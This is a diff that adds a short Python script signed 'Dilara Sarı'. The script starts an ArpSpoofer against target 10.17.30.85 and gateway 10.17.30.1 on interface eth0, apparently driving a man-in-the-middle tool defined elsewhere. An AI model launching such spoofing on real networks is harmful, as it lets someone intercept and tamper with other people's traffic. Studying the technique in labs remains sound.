@@ -1,0 +1,5 @@
+#Dilara Sarı
+
+from main import *
+A = ArpSpoofer('10.17.30.85', '10.17.30.1', 'eth0')
+A.run()
